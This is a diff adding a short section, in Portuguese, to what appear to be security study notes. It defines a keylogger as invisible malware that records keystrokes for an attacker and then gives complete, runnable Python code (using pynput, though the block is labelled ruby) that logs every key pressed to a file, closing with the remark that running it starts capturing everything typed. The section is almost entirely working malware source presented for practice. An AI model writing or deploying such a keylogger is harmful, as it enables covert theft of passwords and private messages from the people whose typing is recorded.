@@ -120,6 +120,48 @@ if __name__=="__main__":
 
 
 # ⌨ Keylogger
+>[!note]
+ O keylogger é um malware que captura tudo que é digitado pelas teclas, ele fica em 2° plano invisivel coletando tudo oquê é digitado e passa tudo para um arquivo `.txt` que é mandado depois para o atacante.
 
+**Com isso vamos praticar e entender como funciona**
+````ruby
+#Sera importado a biblioteca pynput e a funçao keyboard.
+from pynput import keyboard
 
+#Iremos ignorar algumas teclas para não ficar poluido.
+IGNORAR = {
+    keyboard.Key.shift,
+    keyboard.Key.shift_r,
+    keyboard.Key.ctrl_l,
+    keyboard.Key.ctrl_r,
+    keyboard.Key.alt_l,
+    keyboard.Key.alt_r,
+    keyboard.Key.caps_lock,
+    keyboard.Key.cmd
+}
 
+def on_press(key):
+    try:
+        with open("log.txt", "a", encoding="utf-8") as f:
+            f.write(key.char)
+
+    except AttributeError:
+        with open("log.txt", "a", encoding="utf-8") as f:
+            if key == keyboard.Key.space:
+                f.write(" ")
+            elif key == keyboard.Key.enter:
+                f.write("\n")
+            elif key == keyboard.Key.tab:
+                f.write("\t")
+            elif key == keyboard.Key.backspace:
+                f.write(" ")
+            elif key == keyboard.Key.esc:
+                f.write("[ ESC ")
+            elif key in IGNORAR:
+                 pass
+            else:
+                 f.write(f"{key}")
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
+````
+Agora é só executar que ele começa a pegar tudo que é digitado.
